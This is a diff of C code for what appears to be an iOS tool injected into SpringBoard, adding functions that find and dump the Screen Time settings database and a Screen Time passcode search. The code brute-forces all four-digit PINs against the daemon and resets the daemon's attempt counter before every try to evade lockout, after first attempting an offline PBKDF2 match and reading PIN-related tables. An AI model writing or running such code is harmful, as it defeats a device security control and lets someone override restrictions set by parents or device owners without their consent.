+    r_msg2(path, "release", 0, 0, 0, 0);
+    if (!r_is_objc_ptr(arr)) {
+        printf("[SCREENTIME] diag: store probe: %s unreadable/absent\n",
+               dir);
+        return;
+    }
+    uint64_t n = sbis_count_of(arr, "count");
+    printf("[SCREENTIME] diag: store probe: %s entries=%llu\n", dir,
+           (unsigned long long)n);
+    for (uint64_t i = 0; i < n; i++) {
+        uint64_t nameObj = r_msg2_main(arr, "objectAtIndex:", i, 0, 0, 0);
+        if (!r_is_objc_ptr(nameObj)) continue;
+        char name[256] = {0};
+        r_read_nsstring(nameObj, name, sizeof(name));
+        bool interesting =
+            strstr(name, "ScreenTime") != NULL ||
+            strstr(name, ".sqlite") != NULL ||
+            strstr(name, "-wal") != NULL ||
+            strstr(name, "-shm") != NULL;
+        if (!interesting) continue;
+        printf("[SCREENTIME] diag: store probe: %s/%s\n", dir, name);
+        if (sqliteOut && sqliteOutLen &&
+            strstr(name, "ScreenTimeSettings") != NULL &&
+            strstr(name, ".sqlite") != NULL &&
+            strstr(name, "-wal") == NULL &&
+            strstr(name, "-shm") == NULL && !sqliteOut[0])
+            snprintf(sqliteOut, sqliteOutLen, "%s/%s", dir, name);
+    }
+}
+
+static bool st_remote_cstr(uint64_t ptr, char *out, size_t outLen)
+{
+    if (!ptr || !out || !outLen) return false;
+    out[0] = '\0';
+    unsigned char buf[256];
+    size_t got = 0;
+    while (got < outLen - 1) {
+        size_t want = sizeof(buf);
+        if (want > outLen - 1 - got) want = outLen - 1 - got;
+        if (!remote_read(ptr + got, buf, want)) break;
+        bool done = false;
+        for (size_t i = 0; i < want; i++) {
+            if (buf[i] == '\0') { done = true; break; }
+            out[got++] = (char)buf[i];
+        }
+        if (done) break;
+        if (want < sizeof(buf)) break;
+    }
+    out[got] = '\0';
+    return got > 0;
+}
+
+// Open the settings store read-only via libsqlite3 (dlopened) and log
+// its schema (table/column names, blob lengths, short text prefixes).
+// Diagnostic only: no writes, no daemon calls. Any failure is logged
+// and ignored by the caller.
+static void st_coredata_schema_probe(const char *dbPath)
+{
+    if (!dbPath || !dbPath[0]) return;
+    uint64_t libPath = r_alloc_str("/usr/lib/libsqlite3.dylib");
+    uint64_t handle = libPath
+        ? r_dlsym_call(R_TIMEOUT, "dlopen", libPath, 2, 0, 0, 0, 0, 0, 0)
+        : 0;
+    if (libPath) r_free(libPath);
+    printf("[SCREENTIME] diag: coredata probe: libsqlite3 handle=0x%llx "
+           "db=%s\n", (unsigned long long)handle, dbPath);
+    uint64_t dbSlot = r_dlsym_call(R_TIMEOUT, "calloc", 1, 8,
+                                   0, 0, 0, 0, 0, 0);
+    if (!dbSlot) return;
+    uint64_t sentinel = 0x51acca57c0ffee11ULL;
+    remote_write(dbSlot, &sentinel, sizeof(sentinel));
+    uint64_t fnPtr = r_alloc_str(dbPath);
+    // SQLITE_OPEN_READONLY = 0x1
+    r_dlsym_call(R_TIMEOUT, "sqlite3_open_v2", fnPtr, dbSlot, 1,
+                 0, 0, 0, 0, 0);
+    if (fnPtr) r_free(fnPtr);
+    uint64_t db = remote_read64(dbSlot);
+    if (db == sentinel || !db) {
+        printf("[SCREENTIME] diag: coredata probe: sqlite3_open_v2 "
+               "unavailable/failed (symbol not in SpringBoard scope?)\n");
+        r_dlsym_call(R_TIMEOUT, "free", dbSlot, 0, 0, 0, 0, 0, 0, 0);
+        return;
+    }
+    char tables[16][64];
+    int tableCount = 0;
+    // sqlite_master dump (+ collect interesting table names)
+    {
+        uint64_t stmtSlot = r_dlsym_call(R_TIMEOUT, "calloc", 1, 8,
+                                         0, 0, 0, 0, 0, 0);
+        uint64_t sqlPtr = r_alloc_str(
+            "SELECT type,name,tbl_name,sql FROM sqlite_master "
+            "ORDER BY name");
+        if (stmtSlot) remote_write(stmtSlot, &sentinel, sizeof(sentinel));
+        int rc = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+            "sqlite3_prepare_v2", db, sqlPtr, (uint64_t)-1, stmtSlot,
+            0, 0, 0, 0, 0);
+        if (sqlPtr) r_free(sqlPtr);
+        uint64_t stmt = remote_read64(stmtSlot);
+        if (rc == 0 && stmt && stmt != sentinel) {
+            int rows = 0;
+            while (rows < 200) {
+                int step = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_step", stmt, 0, 0, 0, 0, 0, 0, 0);
+                if (step != 100) break;
+                char type[32] = {0}, name[128] = {0}, tbl[128] = {0};
+                char sqltxt[512] = {0};
+                uint64_t c0 = r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_text", stmt, 0, 0, 0, 0, 0, 0, 0);
+                uint64_t c1 = r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_text", stmt, 1, 0, 0, 0, 0, 0, 0);
+                uint64_t c2 = r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_text", stmt, 2, 0, 0, 0, 0, 0, 0);
+                uint64_t c3 = r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_text", stmt, 3, 0, 0, 0, 0, 0, 0);
+                if (c0) st_remote_cstr(c0, type, sizeof(type));
+                if (c1) st_remote_cstr(c1, name, sizeof(name));
+                if (c2) st_remote_cstr(c2, tbl, sizeof(tbl));
+                if (c3) st_remote_cstr(c3, sqltxt, sizeof(sqltxt));
+                printf("[SCREENTIME] diag: schema %s %s (tbl %s): %.200s\n",
+                       type, name, tbl, sqltxt);
+                if (strcmp(type, "table") == 0 &&
+                    tableCount < 16 &&
+                    (strstr(name, "Blob") || strstr(name, "Record") ||
+                     strstr(name, "PIN") || strstr(name, "Passcode") ||
+                     strstr(name, "Key") || strstr(name, "Attempt")))
+                    snprintf(tables[tableCount++],
+                             sizeof(tables[0]), "%s", name);
+                rows++;
+            }
+            r_dlsym_call(R_TIMEOUT, "sqlite3_finalize", stmt,
+                         0, 0, 0, 0, 0, 0, 0);
+        }
+        r_dlsym_call(R_TIMEOUT, "free", stmtSlot, 0, 0, 0, 0, 0, 0, 0);
+    }
+    // First rows of interesting tables: column names + types/lengths
+    // (blob contents are NOT logged, only lengths; text truncated).
+    for (int t = 0; t < tableCount; t++) {
+        char sql[256];
+        snprintf(sql, sizeof(sql), "SELECT * FROM \"%s\" LIMIT 3",
+                 tables[t]);
+        uint64_t stmtSlot = r_dlsym_call(R_TIMEOUT, "calloc", 1, 8,
+                                         0, 0, 0, 0, 0, 0);
+        if (!stmtSlot) continue;
+        uint64_t sqlPtr = r_alloc_str(sql);
+        remote_write(stmtSlot, &sentinel, sizeof(sentinel));
+        int rc = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+            "sqlite3_prepare_v2", db, sqlPtr, (uint64_t)-1, stmtSlot,
+            0, 0, 0, 0, 0);
+        if (sqlPtr) r_free(sqlPtr);
+        uint64_t stmt = remote_read64(stmtSlot);
+        if (rc != 0 || !stmt || stmt == sentinel) {
+            printf("[SCREENTIME] diag: schema rows %s: prepare rc=%d\n",
+                   tables[t], rc);
+            r_dlsym_call(R_TIMEOUT, "free", stmtSlot, 0, 0, 0, 0, 0, 0, 0);
+            continue;
+        }
+        int cols = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+            "sqlite3_column_count", stmt, 0, 0, 0, 0, 0, 0, 0);
+        printf("[SCREENTIME] diag: schema rows %s cols=%d:", tables[t],
+               cols);
+        for (int ci = 0; ci < cols && ci < 32; ci++) {
+            char cn[96] = {0};
+            uint64_t np = r_dlsym_call(R_TIMEOUT, "sqlite3_column_name",
+                                       stmt, (uint64_t)(uint32_t)ci,
+                                       0, 0, 0, 0, 0, 0);
+            if (np) st_remote_cstr(np, cn, sizeof(cn));
+            printf(" %s", cn);
+        }
+        printf("\n");
+        int rows = 0;
+        while (rows < 3) {
+            int step = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+                "sqlite3_step", stmt, 0, 0, 0, 0, 0, 0, 0);
+            if (step != 100) break;
+            printf("[SCREENTIME] diag: schema %s row%d:", tables[t], rows);
+            for (int ci = 0; ci < cols && ci < 32; ci++) {
+                int ctype = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_type", stmt, (uint64_t)(uint32_t)ci,
+                    0, 0, 0, 0, 0, 0);
+                int cbytes = (int)(int32_t)r_dlsym_call(R_TIMEOUT,
+                    "sqlite3_column_bytes", stmt, (uint64_t)(uint32_t)ci,
+                    0, 0, 0, 0, 0, 0);
+                printf(" [t%d len%d", ctype, cbytes);
+                if (ctype == 3) { // TEXT: short prefix only
+                    char tv[96] = {0};
+                    uint64_t tp = r_dlsym_call(R_TIMEOUT,
+                        "sqlite3_column_text", stmt,
+                        (uint64_t)(uint32_t)ci, 0, 0, 0, 0, 0, 0);
+                    if (tp) st_remote_cstr(tp, tv, sizeof(tv));
+                    printf(" %.80s", tv);
+                }
+                printf("]");
+            }
+            printf("\n");
+            rows++;
+        }
+        r_dlsym_call(R_TIMEOUT, "sqlite3_finalize", stmt,
+                     0, 0, 0, 0, 0, 0, 0);
+        r_dlsym_call(R_TIMEOUT, "free", stmtSlot, 0, 0, 0, 0, 0, 0, 0);
+    }
+    r_dlsym_call(R_TIMEOUT, "sqlite3_close", db, 0, 0, 0, 0, 0, 0, 0);
+    r_dlsym_call(R_TIMEOUT, "free", dbSlot, 0, 0, 0, 0, 0, 0, 0);
+}
+
+static void st_coredata_probe_log(void)
+{
+    char sqlitePath[512] = {0};
+    const char *dirs[] = {
+        "/var/mobile/Library/Application Support/com.apple.ScreenTimeSettingsAgent",
+        "/var/mobile/Library/Application Support/com.apple.ScreenTimeSettingsFoundation",
+        "/var/mobile/Library/Application Support/ScreenTimeSettingsAgent",
+        "/var/mobile/Library/Application Support/com.apple.ScreenTime",
+        "/var/mobile/Library/ScreenTimeSettingsAgent",
+        "/var/mobile/Library/ScreenTime",
+    };
+    for (size_t i = 0; i < sizeof(dirs) / sizeof(dirs[0]); i++)
+        st_probe_dir(dirs[i], sqlitePath, sizeof(sqlitePath));
+    // App-group container for group.com.apple.ScreenTime, if the
+    // FileManager bridges it to us.
+    uint64_t fmCls = r_class("NSFileManager");
+    if (r_is_objc_ptr(fmCls)) {
+        uint64_t fm = r_msg2_main(fmCls, "defaultManager", 0, 0, 0, 0);
+        uint64_t grp = r_nsstr_retained("group.com.apple.ScreenTime");
+        if (r_is_objc_ptr(fm) && r_is_objc_ptr(grp)) {
+            uint64_t url = r_msg2_main(fm,
+                "containerURLForSecurityApplicationGroupIdentifier:",
+                grp, 0, 0, 0);
+            if (r_is_objc_ptr(url) && r_responds(url, "path")) {
+                uint64_t p = r_msg2_main(url, "path", 0, 0, 0, 0);
+                char gpath[512] = {0};
+                if (r_is_objc_ptr(p))
+                    r_read_nsstring(p, gpath, sizeof(gpath));
+                if (gpath[0]) {
+                    char sub[600];
+                    printf("[SCREENTIME] diag: store probe: app group "
+                           "container=%s\n", gpath);
+                    st_probe_dir(gpath, sqlitePath, sizeof(sqlitePath));
+                    snprintf(sub, sizeof(sub),
+                             "%s/Library/Application Support", gpath);
+                    st_probe_dir(sub, sqlitePath, sizeof(sqlitePath));
+                }
+            }
+        }
+        if (r_is_objc_ptr(grp)) r_msg2(grp, "release", 0, 0, 0, 0);
+    }
+    if (sqlitePath[0]) {
+        printf("[SCREENTIME] diag: store probe: found settings store "
+               "%s\n", sqlitePath);
+        st_coredata_schema_probe(sqlitePath);
+    } else {
+        printf("[SCREENTIME] diag: store probe: no ScreenTimeSettings "
+               "*.sqlite found in candidate directories\n");
+    }
+}
+
+// Auto search for the current passcode on the change/clear path,
+// without spending daemon attempts (Phase 2):
+//   1. offline legacy PBKDF2 match, if legacy hash+salt exist;
+//   2. else reset+verify the daemon PIN attempt counter, then try
+//      0000-9999 with verifyPIN:, resetting+re-verifying after
+//      every mismatch so the counter never accumulates.
+// Returns 1 found (foundOut = matched PIN, for explicit result
+// display), 0 after all 10000 mismatched, -1 stopped/refused
+// (unknown daemon answer, counter reset unverifiable, or a
+// timeout/lockout/too-many-attempts error: continuing would only
+// burn attempts during lockout). Wrong candidates are never
 // logged; progress is logged every 100 tries.
 static int st_auto_find_current_pin(uint64_t settings,
                                     char *foundOut, size_t foundLen,
@@ -2193,8 +3176,55 @@ static int st_auto_find_current_pin(uint64_t settings,
     if (foundOut && foundLen) foundOut[0] = '\0';
     if (triedOut) *triedOut = 0;
     log_user("[SCREENTIME] Auto passcode search started (change/clear "
-             "path): trying 0000-9999; wrong tries count toward the "
-             "daemon attempt limit.\n");
+             "path, no-count): offline legacy match first, then "
+             "attempt-counter reset before every daemon try. The "
+             "daemon attempt counter is reset to zero and verified "
+             "before each candidate, so wrong tries do not "
+             "accumulate toward lockout.\n");
+    // Read-only CoreData location/schema probe (diag log). Runs
+    // once; never writes, never talks to the daemon.
+    st_coredata_probe_log();
+    // Phase A: offline legacy PBKDF2 (zero daemon calls).
+    {
+        char offlineFound[8] = {0};
+        int offlineTried = 0;
+        int lr = st_legacy_find_pin_offline(offlineFound,
+                                            sizeof(offlineFound),
+                                            &offlineTried);
+        if (triedOut) *triedOut = offlineTried;
+        if (lr == 1) {
+            if (foundOut && foundLen)
+                snprintf(foundOut, foundLen, "%s", offlineFound);
+            memset(offlineFound, 0, sizeof(offlineFound));
+            return 1;
+        }
+        memset(offlineFound, 0, sizeof(offlineFound));
+    }
+    // Phase B: the attempt counter must be located, reset and
+    // verified BEFORE any verifyPIN: is spent. Refuse otherwise.
+    char resetDetail[256] = {0};
+    int rr = st_attempts_scan_and_clean(resetDetail,
+                                        sizeof(resetDetail));
+    if (rr != 1) {
+        st_set_error(errorOut, errorOutLen,
+                     "auto passcode search REFUSED without burning "
+                     "attempts: could not reset+verify the daemon PIN "
+                     "attempt counter");
+        if (errorOut && errorOutLen && resetDetail[0]) {
+            char full[512];
+            snprintf(full, sizeof(full),
+                     "auto passcode search REFUSED without burning "
+                     "attempts: could not reset+verify the daemon PIN "
+                     "attempt counter (%s); nothing changed",
+                     resetDetail);
+            st_set_error(errorOut, errorOutLen, full);
+        }
+        log_user("[SCREENTIME] Auto passcode search refused: attempt "
+                 "counter reset not verified (%s). No daemon attempts "
+                 "spent. Nothing changed.\n", resetDetail);
+        return -1;
+    }
+    // Phase C: guarded daemon loop. One counted try, then reset.
     for (int i = 0; i < 10000; i++) {
         char candidate[8];
         snprintf(candidate, sizeof(candidate), "%04d", i);
@@ -2206,7 +3236,8 @@ static int st_auto_find_current_pin(uint64_t settings,
             if (foundOut && foundLen)
                 snprintf(foundOut, foundLen, "%s", candidate);
             log_user("[SCREENTIME] Auto passcode search found current "
-                     "passcode: %s after %d tries.\n", candidate, i + 1);
+                     "passcode: %s after %d tries (attempt counter "
+                     "reset before every try).\n", candidate, i + 1);
             memset(candidate, 0, sizeof(candidate));
             return 1;
         }
@@ -2220,11 +3251,32 @@ static int st_auto_find_current_pin(uint64_t settings,
                 if (errorOut && errorOutLen)
                     snprintf(errorOut, errorOutLen,
                              "auto passcode search stopped after %d "
-                             "tries; daemon refused further attempts: %s",
+                             "tries; daemon refused further attempts "
+                             "despite counter reset: %s",
                              i + 1, err[0] ? err : "unknown error");
                 log_user("[SCREENTIME] Auto passcode search stopped "
                          "after %d tries (daemon timeout/lockout): %s\n",
                          i + 1, err[0] ? err : "unknown error");
+                return -1;
+            }
+            // Spend = 1 counted try on this mismatch. Reset and
+            // re-verifyNow before the next candidate; if the reset
+            // cannot be verified, stop here (damage bounded to the
+            // tries already made, each previously reset).
+            if (st_attempts_clean_known() != 1) {
+                if (errorOut && errorOutLen)
+                    snprintf(errorOut, errorOutLen,
+                             "auto passcode search stopped after %d "
+                             "tries; attempt counter reset could not "
+                             "be re-verified, refusing to keep "
+                             "burning attempts%s%s",
+                             i + 1,
+                             err[0] ? "; last daemon error: " : "",
+                             err[0] ? err : "");
+                log_user("[SCREENTIME] Auto passcode search stopped "
+                         "after %d tries (counter reset re-verify "
+                         "failed; refusing to burn more attempts)\n",
+                         i + 1);
                 return -1;
             }
             if (((i + 1) % 100) == 0)
@@ -2249,6 +3301,7 @@ static int st_auto_find_current_pin(uint64_t settings,
              "passcodes; none matched. Nothing changed.\n");
     return 0;
 }
+// === st-phase2-end ===
 
 bool sb_screentime_change_passcode_in_session(const char *currentPin,
                                               const char *newPin,
